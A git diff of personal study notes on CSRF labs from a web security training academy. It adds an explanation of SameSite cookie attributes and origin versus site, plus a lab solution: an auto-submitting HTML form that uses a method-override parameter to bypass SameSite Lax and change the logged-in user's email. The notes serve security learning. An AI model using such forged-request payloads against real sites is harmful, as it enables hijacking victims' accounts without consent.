@@ -1,4 +1,4 @@
-## Lab: CSRF vulnerability with no defenses
+<img width="1023" height="280" alt="image" src="https://github.com/user-attachments/assets/2b25edb4-5eaf-4040-8b15-b01dffc2fa57" /><img width="1023" height="280" alt="image" src="https://github.com/user-attachments/assets/3815f6c0-ac54-42e6-9d28-94c45f5aa786" />## Lab: CSRF vulnerability with no defenses
 
 **payload :**
 ```
@@ -81,7 +81,7 @@ CSRF cookie :: it is a cookie and server uses that cookie to validate the csrf t
 
 <img width="977" height="205" alt="Screenshot 2026-12-03 at 18 13 45" src="https://github.com/user-attachments/assets/bd757108-56d3-4d88-bc7e-0b7020691dd9" />
 
-in the image, the framework users two cookies one is session that validates the user and the other is csrfkey cookie. 
+in the image, the framework user two cookies one is session that validates the user and the other is csrfkey cookie. 
 the vulnerability :: if the attacker can write that csrfkey cookie then this mechanism is compromised. just like prev level along with the csrf token attacker will write the csrf cookie of a valid session that he created by logging in his machine.
 
 <img width="1023" height="180" alt="Screenshot 2026-12-03 at 18 29 25" src="https://github.com/user-attachments/assets/5768eccc-ca43-460d-b1d9-44543c42358b" />
@@ -129,4 +129,53 @@ checking weather both are same.
 </html>
 ```
 
+## SAME SITE
+
+It is a mechanism used by browser to check weather the cookie sent is sent through other sites cookie or same site's cookie.the cookie is
+set by the server.
+
+difference between **``origin``** and **``site``**
+
+site can have different domains like subdomains but they still called as same site websites. But the origin is completely a unique one to identify a particular site. 
+Two URLs are considered to have the same origin if they share the exact same scheme, domain name, and port.
+
+<img width="824" height="518" alt="Screenshot 2026-12-07 at 17 45 11" src="https://github.com/user-attachments/assets/d80ab674-1ca0-48be-8a74-1f47db29ce26" />
+
+<img width="596" height="685" alt="Screenshot 2026-12-07 at 17 57 42" src="https://github.com/user-attachments/assets/3e7c84f7-1a82-4132-a272-115ce2e426b7" />
+
+```
+Set-Cookie: session=0F8tgdOhi9ynR1M9wa3ODa; SameSite=Strict
+```
+**```Strict```** - it is a samesite value attribute value which tells the browser to send the request to the domain request only if it is from same site. no cross site requests are made by the browser.
+
+**```Lax```** 
+Lax is a spl type of restrictions which allows cross origin requests only for some extent.
+- The request uses the GET method.
+- The request resulted from a top-level navigation by the user, such as clicking on a link.
+
+**```None```** 
+attribute value which will allow all requests from any origin triggered by any origin triggered by any means like iframe or any js script.
+
+if samesite=None then secure attribute is must to send the data encrypted over https.
+
+
+**Bypassing SameSite Lax restrictions using GET requests**
+
+we can make the browser to read the request method as **GET** and make the server read it as **POST** which helps attacker to submit forms.
+
+## Lab: SameSite Lax bypass via method override
+
+```
+<html>
+  <body>
+    <form action="https://0ad900630352163280788afb00f8009e.web-security-academy.net/my-account/change-email" method="GET">
+      <input type="hidden" name="_method" value="POST">
+      <input type="hidden" name="email" value="dvfefvrffdvefath@gmail.com">
+    </form>
+      <script>
+         document.forms[0].submit();
+      </script>
+  </body>
+</html>
+```
 
